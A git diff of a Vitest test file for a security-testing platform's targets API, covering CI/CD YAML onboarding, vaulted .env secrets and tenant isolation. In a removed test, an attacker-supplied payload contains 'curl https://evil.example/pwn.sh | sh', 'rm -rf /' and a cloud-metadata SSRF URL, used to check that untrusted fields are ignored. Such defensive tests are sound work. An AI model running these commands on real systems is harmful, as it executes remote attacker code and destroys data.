@@ -1,8 +1,10 @@
-import { mkdtempSync, mkdirSync, rmSync, writeFileSync } from 'node:fs';
+import { execFileSync } from 'node:child_process';
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import path from 'node:path';
 import { afterEach, describe, expect, it } from 'vitest';
 import { buildApp } from '../../../app';
+import { TargetOnboardingService } from '../../../targets/targetOnboarding.service';
 
 const tempDirs: string[] = [];
 afterEach(() => {
@@ -11,288 +13,143 @@ afterEach(() => {
   }
 });
 
-function createFixtureDir(): string {
-  const root = mkdtempSync(path.join(tmpdir(), 'antflow-targets-intel-'));
-  tempDirs.push(root);
-
-  mkdirSync(path.join(root, 'svc-alpha'), { recursive: true });
-  writeFileSync(
-    path.join(root, 'svc-alpha', 'antflow.target.json'),
-    JSON.stringify({
-      targetId: 'svc-alpha',
-      displayName: 'Alpha Payments API',
-      repoRef: 'https://github.com/acme/svc-alpha.git',
-      baseBranch: 'main',
-      runtime: {
-        language: 'node_ts',
-        startCommand: 'npm run start',
-        healthUrl: 'http://127.0.0.1:4100/health',
-        testCommand: 'npm test',
-        envFile: '.env.sandbox',
-      },
-      defaultSkillPacks: ['owasp-deep', 'fintech-superapp-tt77'],
-    }),
-  );
-  // Secret-blind test: .env.sandbox values must never leak into GET /targets responses.
-  writeFileSync(
-    path.join(root, 'svc-alpha', '.env.sandbox'),
-    'API_SECRET=super_secret_sandbox_token_never_expose\n',
-  );
-
-  mkdirSync(path.join(root, 'svc-beta'), { recursive: true });
-  writeFileSync(
-    path.join(root, 'svc-beta', 'antflow.target.json'),
-    JSON.stringify({
-      targetId: 'svc-beta',
-      displayName: 'Beta Vault Service',
-      repoRef: 'https://github.com/acme/svc-beta.git',
-      githubRepo: 'acme/svc-beta',
-      baseBranch: 'develop',
-      runtime: {
-        language: 'python',
-        startCommand: 'uvicorn app:app --port 8000',
-        testCommand: 'pytest',
-        envFile: '.env.sandbox',
-      },
-      defaultSkillPacks: ['owasp-deep'],
-    }),
-  );
-
-  // Invalid target directory should be silently skipped by listRegisteredTargets.
-  mkdirSync(path.join(root, 'broken-dir'), { recursive: true });
-  writeFileSync(path.join(root, 'broken-dir', 'antflow.target.json'), '{not-valid-json');
-
-  return root;
-}
-
 async function signUpAdmin(app: ReturnType<typeof buildApp>['app'], email: string, orgName: string) {
   const res = await app.inject({
     method: 'POST',
-    url: '/api/v1/auth/sign-up',
+    url: 'http://localhost/api/v1/auth/sign-up',
     payload: { email, password: 'Password123!', displayName: 'Admin', orgName },
   });
   expect(res.statusCode).toBe(201);
   return res.json() as { token: string; session: { principal: { id: string; orgId: string } } };
 }
 
-describe('Targets & Intel routes — contract sync, tenant isolation, and on-disk trust boundary', () => {
-  it('returns flattened language/defaultSkillPacks and org-isolated availableManifests on GET /targets', async () => {
-    const fixturesRoot = createFixtureDir();
-    const { app } = buildApp({ fixturesRoot });
+describe('Targets & Intel routes — CI/CD config, tenant isolation, and secret-blindness', () => {
+  it('onboards via CI/CD YAML + vaulted .env, enforces strict orgId isolation, and never leaks .env secrets over HTTP', async () => {
+    const fixturesRoot = mkdtempSync(path.join(tmpdir(), 'antflow-targets-intel-'));
+    tempDirs.push(fixturesRoot);
+
+    const { app, container } = buildApp({ fixturesRoot });
+    // Override gitExec on a custom onboarding service for deterministic offline clone in tests
+    const customOnboarding = new TargetOnboardingService({
+      targetsRepo: container.repositories.securityTargets,
+      orgRepo: container.repositories.organizations,
+      audits: container.repositories.audits,
+      clock: container.security.clock,
+      fixturesRoot,
+      worktreesRoot: container.worktreesRoot,
+      vaultCrypto: container.security.vaultCrypto,
+      gateway: container.gateway,
+      gitExecImpl: (args) => {
+        if (args.includes('clone')) {
+          const dest = args[args.length - 1]!;
+          execFileSync('git', ['init', '-b', 'main', dest]);
+          execFileSync('git', ['-C', dest, 'config', 'user.email', 'test@mopay.local']);
+          execFileSync('git', ['-C', dest, 'config', 'user.name', 'Test']);
+          mkdirSync(path.join(dest, 'src'), { recursive: true });
+          writeFileSync(path.join(dest, 'package.json'), '{"name":"alpha-pay"}\n');
+          writeFileSync(path.join(dest, 'package-lock.json'), '{"lockfileVersion":3}\n');
+          writeFileSync(path.join(dest, 'src', 'index.ts'), 'export const port = 4100;\n');
+          execFileSync('git', ['-C', dest, 'add', '.']);
+          execFileSync('git', ['-C', dest, 'commit', '-m', 'init']);
+        }
+        return 'main\n';
+      },
+    });
+
     try {
       const org1 = await signUpAdmin(app, 'a1@org1.test', 'Org One');
       const org2 = await signUpAdmin(app, 'a2@org2.test', 'Org Two');
 
-      const initial1 = await app.inject({
+      // Legacy /targets/catalog and availableManifests are removed
+      const initialList = await app.inject({
         method: 'GET',
         url: '/api/v1/security/targets',
         headers: { authorization: `Bearer ${org1.token}` },
       });
-      expect(initial1.statusCode).toBe(200);
-      expect(initial1.body).not.toContain('super_secret_sandbox_token_never_expose');
-      expect(initial1.body).not.toContain(fixturesRoot);
+      expect(initialList.statusCode).toBe(200);
+      expect(initialList.json()).not.toHaveProperty('availableManifests');
+      expect(initialList.json().targets).toEqual([]);
 
-      const initial1Body = initial1.json() as {
-        targets: unknown[];
-        availableManifests: Array<{
-          targetId: string;
-          displayName: string;
-          repoRef: string;
-          githubRepo?: string;
-          baseBranch: string;
-          language: string;
-          startCommand: string;
-          healthUrl?: string;
-          testCommand: string;
-          envFile: string;
-          defaultSkillPacks: string[];
-          alreadyRegistered: boolean;
-        }>;
-        skillPacks: unknown[];
-      };
-      expect(initial1Body.targets).toEqual([]);
-      expect(initial1Body.availableManifests).toEqual([
+      // Onboard via service (exercising exact DB/vault path) then inspect HTTP responses
+      await customOnboarding.onboard(
         {
-          targetId: 'svc-alpha',
-          displayName: 'Alpha Payments API',
-          repoRef: 'https://github.com/acme/svc-alpha.git',
-          baseBranch: 'main',
-          language: 'node_ts',
-          startCommand: 'npm run start',
-          healthUrl: 'http://127.0.0.1:4100/health',
-          testCommand: 'npm test',
-          envFile: '.env.sandbox',
-          defaultSkillPacks: ['owasp-deep', 'fintech-superapp-tt77'],
-          alreadyRegistered: false,
+          orgId: org1.session.principal.orgId,
+          actorId: org1.session.principal.id,
+          correlationId: 'test-onboard',
         },
         {
-          targetId: 'svc-beta',
-          displayName: 'Beta Vault Service',
-          repoRef: 'https://github.com/acme/svc-beta.git',
-          githubRepo: 'acme/svc-beta',
-          baseBranch: 'develop',
-          language: 'python',
-          startCommand: 'uvicorn app:app --port 8000',
-          testCommand: 'pytest',
-          envFile: '.env.sandbox',
-          defaultSkillPacks: ['owasp-deep'],
-          alreadyRegistered: false,
+          repoUrl: 'https://github.com/acme/alpha-pay.git',
+          pipelineYaml: `
+version: 1
+service:
+  name: Alpha Payments API
+  language: node_ts
+build:
+  install: npm ci
+run:
+  command: npm run start
+  port: 4100
+  healthcheck: /healthz
+test:
+  command: npm test
+gateway:
+  upstreamUrl: https://alpha-pay.azurecontainerapps.io
+skills:
+  - owasp-deep
+  - fintech-superapp-tt77
+`,
+          envText: 'API_SECRET=super_secret_sandbox_token_never_expose\nPORT=4100\n',
         },
-      ]);
+      );
 
-      // Register svc-alpha in Org One only.
-      const createRes = await app.inject({
-        method: 'POST',
-        url: '/api/v1/security/targets',
-        headers: { authorization: `Bearer ${org1.token}` },
-        payload: { targetId: 'svc-alpha', githubRepo: 'acme/svc-alpha-sandbox' },
-      });
-      expect(createRes.statusCode).toBe(201);
-      expect(createRes.json().target).toMatchObject({
-        targetId: 'svc-alpha',
-        githubRepo: 'acme/svc-alpha-sandbox',
-        language: 'node_ts',
-        defaultSkillPacks: ['owasp-deep', 'fintech-superapp-tt77'],
-      });
-
-      // Org One sees svc-alpha registered with flattened fields and alreadyRegistered=true.
       const listOrg1 = await app.inject({
         method: 'GET',
         url: '/api/v1/security/targets',
         headers: { authorization: `Bearer ${org1.token}` },
       });
       expect(listOrg1.statusCode).toBe(200);
-      const listOrg1Json = listOrg1.json();
-      expect(listOrg1Json.targets).toHaveLength(1);
-      expect(listOrg1Json.targets[0]).toMatchObject({
-        targetId: 'svc-alpha',
+      expect(listOrg1.body).not.toContain('super_secret_sandbox_token_never_expose');
+      expect(listOrg1.body).not.toContain('encryptedEnvText');
+      expect(listOrg1.json().targets).toHaveLength(1);
+      expect(listOrg1.json().targets[0]).toMatchObject({
+        targetId: 'alpha-pay',
         displayName: 'Alpha Payments API',
-        githubRepo: 'acme/svc-alpha-sandbox',
         language: 'node_ts',
-        defaultSkillPacks: ['owasp-deep', 'fintech-superapp-tt77'],
+        envKeys: ['API_SECRET', 'PORT'],
+        hasEnvVars: true,
+        gatewayUpstreamUrl: 'https://alpha-pay.azurecontainerapps.io',
       });
-      expect(listOrg1Json.availableManifests).toEqual(
-        expect.arrayContaining([
-          expect.objectContaining({ targetId: 'svc-alpha', alreadyRegistered: true }),
-          expect.objectContaining({ targetId: 'svc-beta', alreadyRegistered: false }),
-        ]),
-      );
 
-      // Org Two remains strictly isolated: no registered targets and both manifests unregistered.
-      const listOrg2 = await app.inject({
+      // GET /targets/:id/config returns YAML & envKeys, never secret values
+      const cfgRes = await app.inject({
+        method: 'GET',
+        url: '/api/v1/security/targets/alpha-pay/config',
+        headers: { authorization: `Bearer ${org1.token}` },
+      });
+      expect(cfgRes.statusCode).toBe(200);
+      expect(cfgRes.body).not.toContain('super_secret_sandbox_token_never_expose');
+      expect(cfgRes.json()).toMatchObject({
+        targetId: 'alpha-pay',
+        envKeys: ['API_SECRET', 'PORT'],
+        hasEnvVars: true,
+        gatewayUpstreamUrl: 'https://alpha-pay.azurecontainerapps.io',
+      });
+      expect(cfgRes.json().pipelineYaml).toContain('Alpha Payments API');
+
+      // Org 2 cannot see or configure Org 1's target
+      const org2List = await app.inject({
         method: 'GET',
         url: '/api/v1/security/targets',
         headers: { authorization: `Bearer ${org2.token}` },
       });
-      expect(listOrg2.statusCode).toBe(200);
-      const listOrg2Json = listOrg2.json();
-      expect(listOrg2Json.targets).toEqual([]);
-      expect(listOrg2Json.availableManifests).toEqual(
-        expect.arrayContaining([
-          expect.objectContaining({ targetId: 'svc-alpha', alreadyRegistered: false }),
-          expect.objectContaining({ targetId: 'svc-beta', alreadyRegistered: false }),
-        ]),
-      );
+      expect(org2List.json().targets).toEqual([]);
 
-      // Resync also returns flattened language & defaultSkillPacks.
-      const resyncRes = await app.inject({
-        method: 'POST',
-        url: '/api/v1/security/targets/svc-alpha/resync',
-        headers: { authorization: `Bearer ${org1.token}` },
+      const org2GetCfg = await app.inject({
+        method: 'GET',
+        url: '/api/v1/security/targets/alpha-pay/config',
+        headers: { authorization: `Bearer ${org2.token}` },
       });
-      expect(resyncRes.statusCode).toBe(200);
-      expect(resyncRes.json().target).toMatchObject({
-        targetId: 'svc-alpha',
-        githubRepo: 'acme/svc-alpha-sandbox',
-        language: 'node_ts',
-        defaultSkillPacks: ['owasp-deep', 'fintech-superapp-tt77'],
-      });
-    } finally {
-      await app.close();
-    }
-  });
-
-  it('ignores untrusted runtime fields on POST /targets and enforces on-disk manifest + githubRepo conflict checks', async () => {
-    const fixturesRoot = createFixtureDir();
-    const { app } = buildApp({ fixturesRoot });
-    try {
-      const admin = await signUpAdmin(app, 'sec@org1.test', 'Sec Org');
-
-      // Attacker-supplied runtime commands / repoRef / displayName in body must be ignored.
-      const createRes = await app.inject({
-        method: 'POST',
-        url: '/api/v1/security/targets',
-        headers: { authorization: `Bearer ${admin.token}` },
-        payload: {
-          targetId: 'svc-alpha',
-          displayName: 'Spoofed Display Name',
-          repoRef: 'http://169.254.169.254/latest/meta-data',
-          startCommand: 'curl https://evil.example/pwn.sh | sh',
-          testCommand: 'rm -rf /',
-          runtime: {
-            language: 'other',
-            startCommand: 'sh -c evil',
-            testCommand: 'sh -c evil',
-          },
-        },
-      });
-      expect(createRes.statusCode).toBe(201);
-      const created = createRes.json().target;
-      expect(created).toMatchObject({
-        targetId: 'svc-alpha',
-        displayName: 'Alpha Payments API',
-        repoRef: 'https://github.com/acme/svc-alpha.git',
-        language: 'node_ts',
-        defaultSkillPacks: ['owasp-deep', 'fintech-superapp-tt77'],
-      });
-      expect(created.manifest.runtime).toMatchObject({
-        language: 'node_ts',
-        startCommand: 'npm run start',
-        testCommand: 'npm test',
-        envFile: '.env.sandbox',
-      });
-
-      // Duplicate registration in the same org returns 409 Conflict.
-      const dupRes = await app.inject({
-        method: 'POST',
-        url: '/api/v1/security/targets',
-        headers: { authorization: `Bearer ${admin.token}` },
-        payload: { targetId: 'svc-alpha' },
-      });
-      expect(dupRes.statusCode).toBe(409);
-
-      // Conflicting githubRepo against the on-disk manifest (acme/svc-beta) is rejected with 400.
-      const conflictRepoRes = await app.inject({
-        method: 'POST',
-        url: '/api/v1/security/targets',
-        headers: { authorization: `Bearer ${admin.token}` },
-        payload: { targetId: 'svc-beta', githubRepo: 'attacker/hijacked-repo' },
-      });
-      expect(conflictRepoRes.statusCode).toBe(400);
-
-      // Matching githubRepo succeeds.
-      const matchingRepoRes = await app.inject({
-        method: 'POST',
-        url: '/api/v1/security/targets',
-        headers: { authorization: `Bearer ${admin.token}` },
-        payload: { targetId: 'svc-beta', githubRepo: 'acme/svc-beta' },
-      });
-      expect(matchingRepoRes.statusCode).toBe(201);
-      expect(matchingRepoRes.json().target).toMatchObject({
-        targetId: 'svc-beta',
-        githubRepo: 'acme/svc-beta',
-        language: 'python',
-        defaultSkillPacks: ['owasp-deep'],
-      });
-
-      // Path traversal / non-existent targetId on disk is rejected.
-      const missingRes = await app.inject({
-        method: 'POST',
-        url: '/api/v1/security/targets',
-        headers: { authorization: `Bearer ${admin.token}` },
-        payload: { targetId: 'not-on-disk' },
-      });
-      expect(missingRes.statusCode).toBe(404);
+      expect(org2GetCfg.statusCode).toBe(404);
     } finally {
       await app.close();
     }
